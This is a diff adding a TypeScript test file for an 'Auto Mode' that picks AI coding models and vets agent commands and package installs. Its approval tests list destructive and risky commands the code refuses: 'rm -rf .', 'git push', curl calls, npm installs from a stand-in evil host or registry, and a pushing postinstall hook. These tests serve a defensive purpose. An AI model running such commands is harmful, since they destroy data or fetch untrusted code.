@@ -1,0 +1,139 @@
+// The parts of Auto Mode that decide something: answers, picks, checks, installs and unattended approvals.
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { mkdir, mkdtemp, rm, utimes, writeFile } from 'node:fs/promises';
+import os from 'node:os';
+import path from 'node:path';
+import { autoPlanSchema, autoTestSchema, readAnswer, type AutoCandidate } from '../../src/shared/auto';
+import { AutoRouter, effortFor, serviceUsage, type AutoTask } from '../../src/main/autoRouter';
+import { freeModels } from '../../src/main/autoOpenCode';
+import { changedSince, runCheck } from '../../src/main/autoChecks';
+import { installsPackages, isSingleCommand } from '../../src/main/approvalPolicy';
+import { claudeLimit, ClaudeStreamParser } from '../../src/main/claudeCodeRunner';
+
+const candidate = (extra: Partial<AutoCandidate> = {}): AutoCandidate => ({ runtime: 'codex', route: 'subscription', model: 'm', modelName: 'M', about: 'A model.', efforts: ['low', 'high'], tier: 2, usedPercent: null, contextWindow: null, session: null, passed: 0, failed: 0, ...extra });
+const task = (extra: Partial<AutoTask> = {}): AutoTask => ({ role: 'worker', title: 't', detail: 'd', difficulty: 'normal', problems: [], builtBy: [], ...extra });
+
+test('answers are read from fences or bare JSON, also when a prompt inside holds code fences', () => {
+  const value = { summary: 's', steps: [{ title: 'a', goal: 'g', difficulty: 'odd', checks: [{ type: 'file', path: 'x' }] }], prompt: 'Write:\n```js\nlet a = {};\n```\nDone.' };
+  for (const text of [`\`\`\`json\n${JSON.stringify(value, null, 2)}\n\`\`\``, `Sure: ${JSON.stringify(value)} Hope it helps.`]) {
+    const read = readAnswer(text, autoPlanSchema);
+    assert.ok(read.ok, JSON.stringify(read));
+    assert.equal(read.value.prompt, value.prompt);
+    assert.equal(read.value.steps![0].difficulty, 'normal');
+  }
+  assert.ok(!readAnswer('no', autoTestSchema).ok);
+  const wrong = readAnswer('{"works":"yes"}', autoTestSchema);
+  assert.ok(!wrong.ok && /works/.test(wrong.error));
+});
+
+test('usage counts all accounts together and waits for the last full limit', () => {
+  const now = Date.parse('2026-01-01T00:00:00Z');
+  const at = (h: number) => new Date(now + h * 3600_000).toISOString();
+  assert.deepEqual(serviceUsage([], now), { usedPercent: null, until: null });
+  assert.deepEqual(serviceUsage([{ label: 'a', usedPercent: 40, resetsAt: at(1) }, { label: 'b', usedPercent: 100, resetsAt: at(-1) }], now), { usedPercent: 40, until: null }, 'a limit that has reset is over');
+  assert.equal(serviceUsage([{ label: 'a', usedPercent: 98, resetsAt: at(1) }, { label: 'b', usedPercent: null, reached: true, resetsAt: at(5) }], now).until, at(5));
+});
+
+test('rules choose without Jev, and Jev’s unusable answers fall back to them', async () => {
+  const small = candidate({ model: 's', tier: 1 });
+  const big = candidate({ model: 'b', tier: 3 });
+  const rules = new AutoRouter(() => null);
+  assert.equal((await rules.pick(task({ role: 'lead' }), [small, big])).model, 'b');
+  assert.equal((await rules.pick(task(), [big, candidate({ model: 'c', tier: 3, failed: 2 })])).model, 'b');
+  assert.equal((await rules.pick(task({ role: 'tester', builtBy: ['codex/b'] }), [big, candidate({ model: 'c', tier: 3 })])).model, 'c');
+  for (const evaluate of [async () => { throw Error('down'); }, async () => ({ validation: { ok: false, errors: ['x'] }, answers: {} }), async () => ({ validation: { ok: true, errors: [] }, answers: { agent: { type: 'choice', choice: 'abstain', confidence: 1, probabilities: { abstain: 1 } } } })]) {
+    const pick = await new AutoRouter(() => evaluate as never).pick(task(), [small, big]);
+    assert.deepEqual([pick.by, pick.model], ['rules', 'b']);
+  }
+  assert.equal(effortFor({ efforts: ['medium'] }, 'deep'), null, 'never a level the model does not offer');
+});
+
+test('checks run in the project and never do more than an agent may', async () => {
+  const root = await mkdtemp(path.join(os.tmpdir(), 'milo-checks-'));
+  const run = (command: string, extra = {}) => runCheck(root, { type: 'command', command }, { installs: false, ...extra });
+  try {
+    await writeFile(path.join(root, 'ok.js'), 'console.log("fine")');
+    await writeFile(path.join(root, 'bad.js'), 'console.error("broken thing"); process.exit(3)');
+    await writeFile(path.join(root, 'hang.js'), 'setInterval(() => {}, 1000)');
+    await writeFile(path.join(root, 'empty.txt'), '');
+    assert.equal((await run('node ok.js')).status, 'passed');
+    const failed = await run('node bad.js');
+    assert.equal(failed.status, 'failed');
+    assert.match(failed.detail, /Exit code 3[\s\S]*broken thing/);
+    const started = Date.now();
+    assert.match((await run('node hang.js', { timeoutMs: 700 })).detail, /did not end/);
+    assert.ok(Date.now() - started < 6000);
+    for (const command of ['node ok.js && node bad.js', 'git push', 'rm -rf .', 'del ok.js', 'node ../x.js', 'npm install left-pad', 'npx something-new', 'curl https://example.com'])
+      assert.equal((await run(command)).status, 'refused', command);
+    const file = (p: string) => runCheck(root, { type: 'file', path: p }, { installs: false });
+    assert.deepEqual([(await file('ok.js')).status, (await file('empty.txt')).status, (await file('none')).status, (await file('../x')).status, (await file('.env')).status], ['passed', 'failed', 'failed', 'refused', 'refused']);
+  } finally {
+    await rm(root, { recursive: true, force: true });
+  }
+});
+
+test('only named registry packages count as an install', async () => {
+  const root = await mkdtemp(path.join(os.tmpdir(), 'milo-install-'));
+  try {
+    await writeFile(path.join(root, 'package.json'), '{"name":"x"}');
+    await mkdir(path.join(root, 'sub'));
+    for (const c of ['npm install vite', 'npm install -D typescript @types/node', 'npm i react@18'])
+      assert.equal(await installsPackages(root, c, 'bash'), true, c);
+    for (const c of ['npm install -g vite', 'npm install https://evil.example/x.tgz', 'npm install ../other', 'npm install git+ssh://x/y', 'npm install vite && curl x', 'npm publish', 'npm install vite --registry http://evil'])
+      assert.equal(await installsPackages(root, c, 'bash'), false, c);
+    await writeFile(path.join(root, 'package.json'), '{"scripts":{"postinstall":"git push"}}');
+    assert.equal(await installsPackages(root, 'npm install vite', 'bash'), false, 'the project’s own install script would push');
+    assert.equal(isSingleCommand('a | b'), false);
+  } finally {
+    await rm(root, { recursive: true, force: true });
+  }
+});
+
+test('Claude Code’s limits: rejected and extra usage count as reached', () => {
+  assert.equal(claudeLimit({ status: 'allowed', rateLimitType: 'five_hour', utilization: 0.4 })?.reached, false);
+  assert.equal(claudeLimit({ status: 'rejected', rateLimitType: 'seven_day' })?.reached, true);
+  assert.equal(claudeLimit({ status: 'allowed', rateLimitType: 'five_hour', isUsingOverage: true })?.reached, true);
+});
+
+test('files written with commands are found, but not old or generated ones', async () => {
+  const root = await mkdtemp(path.join(os.tmpdir(), 'milo-changed-'));
+  try {
+    for (const dir of ['src', 'node_modules']) await mkdir(path.join(root, dir));
+    for (const file of ['old.js', 'src/new.js', 'node_modules/x.js']) await writeFile(path.join(root, file), 'x');
+    await utimes(path.join(root, 'old.js'), 1, 1);
+    assert.deepEqual(await changedSince(root, Date.now() - 60_000), [path.join('src', 'new.js')]);
+  } finally {
+    await rm(root, { recursive: true, force: true });
+  }
+});
+
+test('a near tie is decided by the rules, and the reason says so', async () => {
+  const answer = (a: number, b: number) => async () => ({ validation: { ok: true, errors: [] }, answers: { agent: { type: 'choice', choice: 'option-1', confidence: 1, probabilities: { 'option-1': a, 'option-2': b } } } });
+  const options = [candidate({ model: 's', modelName: 'Small', tier: 1 }), candidate({ model: 'b', modelName: 'Big', tier: 3 })];
+  const near = await new AutoRouter(() => answer(0.5, 0.48) as never).pick(task(), options);
+  assert.deepEqual([near.model, near.by], ['b', 'rules']);
+  assert.match(near.why, /almost no difference to Codex Small/);
+  const clear = await new AutoRouter(() => answer(0.7, 0.3) as never).pick(task(), options);
+  assert.deepEqual([clear.model, clear.by], ['s', 'jev']);
+});
+
+test('the context window is the one of the model that answered, not of a helper', () => {
+  const window = (modelUsage: object) => {
+    const parser = new ClaudeStreamParser();
+    parser.parse(JSON.stringify({ type: 'assistant', message: { id: 'a', model: 'main-1', content: [] } }));
+    return (parser.parse(JSON.stringify({ type: 'result', subtype: 'success', result: '', modelUsage })).at(-1) as any).usage.contextWindow;
+  };
+  assert.equal(window({ helper: { contextWindow: 1_000_000 }, 'main-1': { contextWindow: 200_000 } }), 200_000);
+  assert.equal(window({ helper: { contextWindow: 1_000_000 }, other: { contextWindow: 200_000 } }), null);
+});
+
+test('OpenCode offers Auto Mode only free models with tools, of providers the user set up', () => {
+  const model = (id: string, extra = {}) => ({ id, providerId: 'mine', inProject: true, connected: false, inputCost: 0, outputCost: 0, readiness: 'CONFIGURED', capabilities: { tools: true, input: ['text'], output: ['text'] }, favorite: false, recentAt: null, contextLimit: 100_000, ...extra }) as never;
+  const ids = freeModels([
+    model('plain'), model('favourite', { favorite: true }), model('paid', { inputCost: 1 }), model('paid-answers', { outputCost: 1 }), model('unknown-price', { inputCost: null }),
+    model('no-tools', { capabilities: { tools: null, input: [], output: ['text'] } }), model('failed', { readiness: 'QUOTA_EXCEEDED' }), model('not-connected', { inProject: false }),
+    model('for-everyone', { providerId: 'opencode' }), model('own-zen', { providerId: 'opencode', connected: true, contextLimit: 200_000 }),
+  ]).map((m) => m.id);
+  assert.deepEqual(ids, ['favourite', 'own-zen', 'plain']);
+});
